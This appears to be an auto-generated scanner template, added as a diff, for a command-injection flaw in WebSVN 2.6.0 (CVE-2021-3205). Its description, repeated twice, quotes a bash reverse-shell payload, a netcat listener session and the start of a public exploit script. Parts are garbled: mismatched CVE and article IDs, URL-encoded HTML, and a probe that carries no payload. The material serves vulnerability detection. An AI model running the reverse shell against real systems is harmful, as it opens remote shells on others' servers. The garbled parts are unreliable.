@@ -1,0 +1,133 @@
+Id:
+VulnIde: 'vuln-Tss-5947'
+Name: 'CVE-2021-3205-'
+CVEId: 'CVE-2021-3205'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/websvn/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2021-3205-
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECVE—2021 — 3205—websvn—2.6.0以下是CVE—2021 — 3205—websvn—2.6.0的所有列表。%3C/h1%3E
+  %3Cp%3E这是对UTE-2021-3205的利用，这是search.php路径上命令注入的Web漏洞，该利用漏洞允许执行命令。%3C/p%3E
+  %3Ch3%3E要求%3C/h3%3E
+  %3Cp%3E选择解析、信号、请求%3C/p%3E
+  %3Ch3%3E用途%3C/h3%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E❯ python3 CVE-2021-3205.py --url http://10.0.2.168/websvn/ --payload "bash -c 'bash -i >& /dev/tcp/10.0.2.133/443 0>&1'"
+  ...
+  ❯ nc -nlvp 443
+  listening on [any] 443 ...
+  connect to [10.0.2.133] from (UNKNOWN) [10.0.2.168] 34174
+  bash: cannot set terminal process group (357): Inappropriate ioctl for device
+  bash: no job control in this shell
+  www-data@agent:~/html/websvn$ id
+  id
+  uid=33(www-data) gid=33(www-data) groups=33(www-data)
+  www-data@agent:~/html/websvn$ 
+  %3C/pre%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # Exploit Author: FredBrave
+  # CVE: CVE-2021-32305
+  # Exploit: Websvn 2.6.0 - RCE (Unauthenticated)
+  import optparse, requests, sys, urllib, signal
+  # Functions
+  def helpPanel():
+      print("\n\nExample of the use:\n")
+      print('python3 exploit.py --url http://10.0.2.1/websvn/ --payload "bash -c \'bash -i >& /dev/tcp/10.0.2.2/443 0>&1\'"\n\n\n')
+      sys.exit(1)
+  def exiting(sig, frame):
+      print("\n\n\nExiting of program...")
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-10834）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110834
+  https://github.com/FredBrave/CVE-2021-3205-websvn-2.6.0
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2021-3205-
+    Description: |
+      【语料描述】CVE-2021-3205-
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECVE—2021 — 3205—websvn—2.6.0以下是CVE—2021 — 3205—websvn—2.6.0的所有列表。%3C/h1%3E
+      %3Cp%3E这是对UTE-2021-3205的利用，这是search.php路径上命令注入的Web漏洞，该利用漏洞允许执行命令。%3C/p%3E
+      %3Ch3%3E要求%3C/h3%3E
+      %3Cp%3E选择解析、信号、请求%3C/p%3E
+      %3Ch3%3E用途%3C/h3%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E❯ python3 CVE-2021-3205.py --url http://10.0.2.168/websvn/ --payload "bash -c 'bash -i >& /dev/tcp/10.0.2.133/443 0>&1'"
+      ...
+      ❯ nc -nlvp 443
+      listening on [any] 443 ...
+      connect to [10.0.2.133] from (UNKNOWN) [10.0.2.168] 34174
+      bash: cannot set terminal process group (357): Inappropriate ioctl for device
+      bash: no job control in this shell
+      www-data@agent:~/html/websvn$ id
+      id
+      uid=33(www-data) gid=33(www-data) groups=33(www-data)
+      www-data@agent:~/html/websvn$ 
+      %3C/pre%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # Exploit Author: FredBrave
+      # CVE: CVE-2021-32305
+      # Exploit: Websvn 2.6.0 - RCE (Unauthenticated)
+      import optparse, requests, sys, urllib, signal
+      # Functions
+      def helpPanel():
+          print("\n\nExample of the use:\n")
+          print('python3 exploit.py --url http://10.0.2.1/websvn/ --payload "bash -c \'bash -i >& /dev/tcp/10.0.2.2/443 0>&1\'"\n\n\n')
+          sys.exit(1)
+      def exiting(sig, frame):
+          print("\n\n\nExiting of program...")
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-10834）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-10834)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-10834). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
